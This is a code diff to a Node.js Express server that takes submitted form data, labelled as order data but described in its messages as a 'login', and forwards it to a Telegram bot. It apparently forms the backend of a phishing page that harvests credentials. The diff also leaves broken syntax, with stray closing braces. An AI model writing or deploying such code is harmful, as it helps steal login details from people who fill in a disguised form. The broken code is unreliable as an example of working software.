@@ -10,15 +10,15 @@ app.use(express.json());
 app.use(express.static(path.join(__dirname, '..', 'frontend')));
 
 // Endpoint that receives order data from frontend
-app.post('/api/loginForm', async (req, res) => {
+app.post('/api/FormData', async (req, res) => {
   try {
-    const { formData } = req.body;
+    const { FormData } = req.body;
 
-    if (!formData) {
+    if (!FormData) {
       return res.status(400).json({ ok: false, error: 'Missing "login" field' });
     }
 
-    const text = `🛒 Newl login Received\n\nOrder: ${formData}`;
+    const text = `🛒 Newl login Received\n\nFormData: ${FormData}`;
 
     const telegramUrl = `https://api.telegram.org/bot${process.env.TELEGRAM_BOT_TOKEN}/sendMessage`;
 
@@ -38,13 +38,15 @@ app.post('/api/loginForm', async (req, res) => {
       return res.status(500).json({ ok: false, error: tgData.description });
     }
 
-    console.log(`✅ Forwarded to Telegram: "${order}"`);
+    console.log(`✅ Forwarded to Telegram: "${FormData}"`);
     res.json({ ok: true, message: 'await for the details confirmation'});
   } catch (err) {
     console.error('Server error:', err);
     res.status(500).json({ ok: false, error: err.message });
   }
 });
+
 app.listen(PORT, '0.0.0.0', () => {
   console.log(`🚀 Server listening on 0.0.0.0:${PORT}`);
-}););
+});;
+});
